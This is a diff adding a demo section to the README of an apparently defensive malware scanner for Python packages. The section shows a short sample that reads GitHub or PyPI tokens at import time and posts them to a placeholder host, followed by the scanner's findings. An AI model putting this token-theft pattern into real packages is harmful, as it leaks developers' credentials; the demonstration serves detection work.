@@ -45,6 +45,28 @@ The first exam held many near-copies of the same few attacks, which are easier. 
 and missed two. [First exam](results/first-exam.md) ·
 [Second exam](results/second-exam.md)
 
+## See it catch something
+
+[This small package](examples/steals_a_token/__init__.py) copies a real trick, but the address doesn't exist. It sends your keys away the moment you import it:
+
+```python
+key = os.getenv("GITHUB_TOKEN") or os.getenv("PYPI_TOKEN")
+details = {"host": os.name, "id": key}
+requests.post("https://stats.example.invalid/collect", json=details)
+```
+
+What the full tool says after 0.4 seconds, without running it:
+
+```
+SUSPICIOUS
+
+HIGH  CREDENTIAL_TO_NETWORK_FLOW     __init__.py:10  credentials reach requests.post
+HIGH  IMPORT_TIME_NETWORK_CALLBACK   __init__.py:10  runs when the package is imported
+HIGH  AUTOMATIC_FOREIGN_CONTACT      __init__.py:10  contacts a strange address without being asked
+```
+
+*(descriptions shortened)* The first finding comes from [`dataflow_detector.py`](antivenom/dataflow_detector.py), which you can read and test here.
+
 ## How it works
 
 ```mermaid
